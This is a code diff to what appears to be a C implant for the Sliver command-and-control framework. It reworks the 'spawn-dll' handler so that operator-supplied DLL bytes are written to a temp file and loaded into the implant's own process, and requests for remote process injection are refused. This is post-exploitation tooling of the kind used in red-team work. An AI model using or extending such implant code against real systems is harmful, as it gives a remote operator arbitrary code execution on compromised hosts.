@@ -1561,15 +1561,94 @@ static int handle_ssh_command(const sliver_envelope_t *req, sliver_buf_t *out) {
 }
 
 int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
+  /* SpawnDllReq { Data=1, ProcessName=2, Args=4, Response=9, ProcessArgs=11 }
+
+   * Data is the library to load and it is what gets loaded now; before v0.28 W2 this handler ignored
+   * the request and self-loaded a hardcoded file name.
+   * ProcessName / Args / ProcessArgs describe the *remote* case (inject into another process). This
+   * implant cannot do that, and answering "ok" after a self-load would leave the operator believing
+   * the DLL ran in the target - so it is refused explicitly instead. */
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+  char process_name[256];
+  char args[512];
+  char process_args[512];
+  char path[512];
+  sliver_reader_t r;
+  uint32_t field, wire;
   int rc;
-  (void)req;
-  /* Stage C step 1: self-load only, no remote injection. */
-  rc = sliver_dll_load("sliver_payload.dll", NULL);
+
+  process_name[0] = 0;
+  args[0] = 0;
+  process_args[0] = 0;
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    char *dst = NULL;
+    size_t cap = 0;
+    if (wire != 2) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
+      }
+      continue;
+    }
+    if (field == 1) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "spawn-dll: malformed Data");
+      }
+      continue;
+    }
+    switch (field) {
+      case 2: dst = process_name; cap = sizeof(process_name); break;
+      case 4: dst = args; cap = sizeof(args); break;
+      case 11: dst = process_args; cap = sizeof(process_args); break;
+      default: break;
+    }
+    if (dst == NULL) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
+      }
+      continue;
+    }
+    {
+      size_t n = 0;
+      const uint8_t *bytes = NULL;
+      if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
+      }
+      if (n >= cap) {
+        n = cap - 1;
+      }
+      memcpy(dst, bytes, n);
+      dst[n] = 0;
+    }
+  }
+  if (process_name[0] != 0) {
+    LOG_WARN("spawn-dll: remote injection into '%s' is not supported", process_name);
+    return sliver_empty_response_encode(
+        out, "spawn-dll: injecting into another process is not implemented "
+             "(ProcessName must be empty for a self-load)");
+  }
+  if (data == NULL || data_len == 0) {
+    return sliver_empty_response_encode(out, "spawn-dll: Data is required");
+  }
+  if (sliver_temp_write(".dll", data, data_len, path, sizeof(path)) != 0) {
+    /* Name the directory and the errno: "cannot write" alone made an earlier failure impossible to
+     * diagnose from the operator side. */
+    char dir[512];
+    char err[640];
+    (void)sliver_temp_dir(dir, sizeof(dir));
+    (void)snprintf(err, sizeof(err), "spawn-dll: cannot write the library to %s (errno %d)", dir,
+                   errno);
+    return sliver_empty_response_encode(out, err);
+  }
+  rc = sliver_dll_load(path, NULL);
+  (void)remove(path);
   if (rc < 0) {
     char err[160];
     (void)snprintf(err, sizeof(err), "spawn-dll: cannot load the payload (%d)", -rc);
     return sliver_empty_response_encode(out, err);
   }
+  LOG_DEBUG("spawn-dll: self-loaded %u bytes from %s", (unsigned)data_len, path);
   return sliver_empty_response_encode(out, NULL);
 }
 
